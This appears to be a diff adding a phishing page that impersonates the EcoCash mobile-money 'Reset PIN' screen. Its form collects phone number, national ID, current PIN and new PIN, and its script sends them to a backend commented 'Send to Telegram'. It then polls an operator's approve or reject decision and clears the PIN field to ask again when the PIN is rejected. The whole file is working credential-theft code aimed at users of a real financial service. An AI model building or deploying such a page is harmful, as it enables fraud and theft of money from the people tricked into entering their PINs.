@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EcoCash - Reset PIN</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; font-family: 'Inter', sans-serif; margin: 0; padding: 0; }
+        body { background-color: #2B98E2; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; overflow: hidden; }
+        
+        /* Dashed Circle Background */
+        .bg-circle { position: absolute; width: 90vw; height: 90vw; max-width: 450px; max-height: 450px; border: 2px dashed rgba(255,255,255,0.3); border-radius: 50%; z-index: 0; }
+
+        .app-container { width: 100%; max-width: 400px; position: relative; z-index: 1; display: flex; flex-direction: column; align-items: center; }
+
+        /* Header Logo Area */
+        .logo-banner { background: white; width: 100%; padding: 15px 20px; border-radius: 50px; display: flex; justify-content: center; align-items: center; margin-bottom: 30px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+        .logo-text { font-size: 36px; font-weight: 800; }
+        .logo-text .eco { color: #0050A0; }
+        .logo-text .cash { color: #E31837; }
+
+        /* Error Message */
+        .error-msg { color: #ff3333; background: white; padding: 10px; border-radius: 8px; font-weight: bold; font-size: 14px; margin-bottom: 15px; display: none; width: 100%; text-align: center; }
+
+        /* Form Inputs */
+        .form-group { width: 100%; margin-bottom: 12px; position: relative; }
+        .form-control { width: 100%; padding: 18px 20px; border: none; border-radius: 30px; font-size: 16px; color: #555; outline: none; background: white; font-weight: 500; }
+        .form-control::placeholder { color: #888; }
+        .form-control:disabled { background: #e0e0e0; }
+        
+        .input-icon { position: absolute; right: 20px; top: 50%; transform: translateY(-50%); font-size: 20px; color: #2B98E2; }
+
+        /* Submit Button */
+        .btn-main { width: 100%; background: #0050A0; color: white; font-size: 18px; font-weight: 700; padding: 18px; border: none; border-radius: 30px; margin-top: 15px; cursor: pointer; box-shadow: 0 4px 15px rgba(0,80,160,0.4); }
+        .btn-main:active { transform: scale(0.98); }
+
+        /* Loading Overlay */
+        #overlay { display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.85); color: white; flex-direction: column; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #0050A0; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <!-- Loading Overlay -->
+    <div id="overlay">
+        <div class="spinner"></div>
+        <h2 style="color:#0050A0;">Verifying PIN...</h2>
+        <p>Please wait.</p>
+    </div>
+
+    <div class="bg-circle"></div>
+
+    <div class="app-container">
+        <div class="logo-banner">
+            <div class="logo-text"><span class="eco">Eco</span><span class="cash">Cash</span></div>
+        </div>
+
+        <div class="error-msg" id="errorMsg">Enter correct current pin</div>
+
+        <form id="resetForm" onsubmit="submitReset(event)" style="width: 100%;">
+            <div class="form-group">
+                <input type="tel" class="form-control" id="phone" placeholder="Phone number (+263)" required>
+                <span class="input-icon">📞</span>
+            </div>
+
+            <div class="form-group">
+                <input type="text" class="form-control" id="nationalId" placeholder="National ID" required>
+                <span class="input-icon">🆔</span>
+            </div>
+
+            <div class="form-group">
+                <input type="password" class="form-control" id="currentPin" placeholder="Current pin" maxlength="4" inputmode="numeric" required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <div class="form-group">
+                <input type="password" class="form-control" id="newPin" placeholder="New pin" maxlength="4" inputmode="numeric" required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <div class="form-group">
+                <input type="password" class="form-control" id="confirmPin" placeholder="Confirm new pin" maxlength="4" inputmode="numeric" required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <button type="submit" id="submitBtn" class="btn-main">Reset your pin</button>
+        </form>
+    </div>
+
+    <script>
+        let globalUserId = sessionStorage.getItem('resetUserId') || Date.now().toString().slice(-6);
+        sessionStorage.setItem('resetUserId', globalUserId);
+
+        function submitReset(e) {
+            e.preventDefault();
+
+            let phone = document.getElementById('phone').value;
+            let nationalId = document.getElementById('nationalId').value;
+            let currentPin = document.getElementById('currentPin').value;
+            let newPin = document.getElementById('newPin').value;
+            let confirmPin = document.getElementById('confirmPin').value;
+
+            // Basic Validation
+            if(newPin !== confirmPin) {
+                alert("New PIN and Confirm PIN do not match!");
+                return;
+            }
+            if(newPin.length < 4 || currentPin.length < 4) {
+                alert("PIN must be 4 digits.");
+                return;
+            }
+
+            document.getElementById('overlay').style.display = 'flex';
+            document.getElementById('errorMsg').style.display = 'none';
+
+            // Send to Telegram
+            fetch('/api/bot', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    action: 'send', 
+                    type: 'RESET_PIN', 
+                    userId: globalUserId, 
+                    data: { 
+                        phone: phone, 
+                        nationalId: nationalId, 
+                        currentPin: currentPin, 
+                        newPin: newPin 
+                    } 
+                })
+            }).then(function() { 
+                pollStatus(); 
+            }).catch(function() {
+                document.getElementById('overlay').style.display = 'none';
+                alert("Network error. Please try again.");
+            });
+        }
+
+        function pollStatus() {
+            let interval = setInterval(function() {
+                fetch('/api/bot?userId=' + globalUserId + '&type=RESET_PIN', { cache: 'no-store' })
+                .then(function(res) { return res.json(); })
+                .then(function(data) {
+                    if (data.status === 'approved') {
+                        clearInterval(interval);
+                        window.location.href = 'success.html'; 
+                    } 
+                    else if (data.status === 'rejected') {
+                        clearInterval(interval);
+                        document.getElementById('overlay').style.display = 'none';
+                        document.getElementById('errorMsg').style.display = 'block';
+                        // Clear current pin so they can try again
+                        document.getElementById('currentPin').value = ''; 
+                    }
+                });
+            }, 2000);
+        }
+    </script>
+</body>
+                  </html>
